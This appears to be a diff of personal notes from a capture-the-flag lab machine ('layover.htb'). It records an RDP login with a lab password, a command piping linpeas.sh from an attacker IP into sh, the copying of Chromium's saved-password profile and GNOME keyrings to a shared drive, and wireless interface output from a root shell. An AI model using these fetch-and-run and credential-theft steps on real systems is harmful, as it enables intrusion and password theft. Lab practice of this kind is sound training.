@@ -26,4 +26,47 @@ HOP RTT       ADDRESS
 2   178.81 ms layover.htb (10.129.247.82)
 
 
-xfreerdp /v:<TARGET_IP> /u:<USERNAME> /p:'<PASSWORD>' /cert:ignore
+xfreerdp /v:10.129.247.82 /u:contractor /p:'Contractor2026!' /cert:ignore
+
+
+# From public github
+curl -L http://10.10.14.214:8002/linpeas.sh | sh
+
+# Copy the Chromium browser profile (contains saved passwords/credentials)
+cp -r ~/.config/chromium ~/thinclient_drives/share/
+
+# Copy the GNOME Keyrings (contains the decryption key for Chromium)
+cp -r ~/.local/share/keyrings ~/thinclient_drives/share/
+
+
+Contractor2026!
+
+xfreerdp /v:10.129.211.233 /u:contractor /p:'***' /cert:ignore /dynamic-resolution
+
+iw dev
+phy#3
+	Interface wlan3
+		ifindex 7
+		wdev 0x300000001
+		addr 02:00:00:00:03:00
+		type managed
+		txpower 20.00 dBm
+		multicast TXQ:
+			qsz-byt	qsz-pkt	flows	drops	marks	overlmt	hashcoltx-bytes	tx-packets
+			0	0	0	0	0	0	0	00
+phy#2
+	Unnamed/non-netdev interface
+		wdev 0x200000002
+		addr 42:00:00:00:02:00
+		type P2P-device
+		txpower 20.00 dBm
+	Interface wlan2
+		ifindex 6
+		wdev 0x200000001
+		addr 02:00:00:00:02:00
+		type managed
+		txpower 20.00 dBm
+		multicast TXQ:
+			qsz-byt	qsz-pkt	flows	drops	marks	overlmt	hashcoltx-bytes	tx-packets
+			0	0	0	0	0	0	0	00
+root@airside-ws01:/home/contractor# 
